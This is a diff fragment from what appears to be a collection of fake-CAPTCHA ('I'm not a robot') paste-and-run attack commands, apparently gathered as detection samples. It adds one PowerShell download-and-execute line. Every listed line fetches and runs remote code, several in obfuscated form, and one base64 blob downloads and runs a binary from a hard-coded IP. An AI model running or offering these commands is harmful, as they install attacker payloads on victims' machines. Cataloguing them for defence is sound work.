@@ -42,6 +42,7 @@ cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application
 cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m <URL>>wy7&f^indstr /c:\"$bu9brrny=1\" wy7>zuo.ps1&type zuo.ps1|power^shell -
 cmd /c start /min powershell -NoProfile -WindowStyle Hidden \"iwr '<URL>' | iex\" # I am not a robot: Cloudflare Verification ID: 5FZ-41P
 echo \"Y3VybCAtcyAtbyAvdG1wL2Nocm9tZSBodHRwOi8vODUuMTkzLjY4LjI0NC9kL3U0NzU3NjQ5MDsgY2htb2QgK3ggL3RtcC9jaHJvbWU7IC90bXAvY2hyb21lID4gL2Rldi9udWxsIDI+JjEgJiBkaXNvd24=\" | base64 -d | bash ; curl -fsS '<URL>' >/dev/null
+iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit
 powershell \"&{&{filter _jdvx{&($($l='';(73, 110, 118, 111, 107, 101, 45, 69, 120, 112, 114, 101, 115, 115, 105, 111, 110)|%{$l=$l+[char]$_};$l)) $_}; $($ve={.('i'+'r'+'m') ('Xcn3usb.com/u7UYX'-replace'^X|X$','')}; $h={& $ve}; & $h)|_jdvx}}\"
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
 powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('<URL>')\\\"\",
